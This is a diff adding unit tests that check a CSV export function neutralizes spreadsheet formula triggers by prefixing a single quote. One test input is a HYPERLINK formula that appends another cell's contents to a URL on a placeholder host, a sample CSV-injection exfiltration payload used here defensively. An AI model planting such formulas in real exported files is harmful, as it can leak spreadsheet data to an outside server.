@@ -93,6 +93,66 @@ describe("toCsv", () => {
   });
 });
 
+/*
+ * Spreadsheet apps evaluate a cell that begins with =, +, -, @, tab or CR as a
+ * formula. Exports carry text people typed (display names, notes), so such a
+ * cell must open as plain text.
+ */
+describe("toCsv formula neutralization", () => {
+  it.each([
+    ["=SUM(A1:A2)", "'=SUM(A1:A2)"],
+    ["+1+1", "'+1+1"],
+    ["-2+3", "'-2+3"],
+    ["@SUM(1)", "'@SUM(1)"],
+  ])(
+    "given a cell starting with a formula trigger (%s) > prefixes a single quote",
+    (raw, expected) => {
+      expect(lines(toCsv([{ name: raw, note: "ok" }], columns))[1]).toBe(
+        `${expected},ok`,
+      );
+    },
+  );
+
+  it("given a leading tab > prefixes a single quote", () => {
+    expect(lines(toCsv([{ name: "\tcmd", note: "ok" }], columns))[1]).toBe(
+      "'\tcmd,ok",
+    );
+  });
+
+  it("given a leading carriage return > prefixes a quote and still RFC 4180-quotes the field", () => {
+    expect(toCsv([{ name: "\r=1", note: "ok" }], columns)).toBe(
+      'Name,Note\r\n"\'\r=1",ok',
+    );
+  });
+
+  it("given a formula that also needs quoting > neutralizes then quotes and escapes once", () => {
+    const csv = toCsv(
+      [{ name: '=HYPERLINK("https://x.test/?"&A2,"open")', note: "ok" }],
+      columns,
+    );
+    expect(lines(csv)[1]).toBe(
+      '"\'=HYPERLINK(""https://x.test/?""&A2,""open"")",ok',
+    );
+  });
+
+  it("given plain signed numbers > leaves them numeric", () => {
+    const csv = toCsv(
+      [
+        { name: -12.5, note: "-3" },
+        { name: "+4", note: "-0.25" },
+      ],
+      columns,
+    );
+    expect(lines(csv).slice(1)).toEqual(["-12.5,-3", "+4,-0.25"]);
+  });
+
+  it("given a trigger character after the first position > leaves the cell alone", () => {
+    expect(lines(toCsv([{ name: "a=b", note: "x-y" }], columns))[1]).toBe(
+      "a=b,x-y",
+    );
+  });
+});
+
 describe("downloadCsv", () => {
   afterEach(() => {
     vi.unstubAllGlobals();
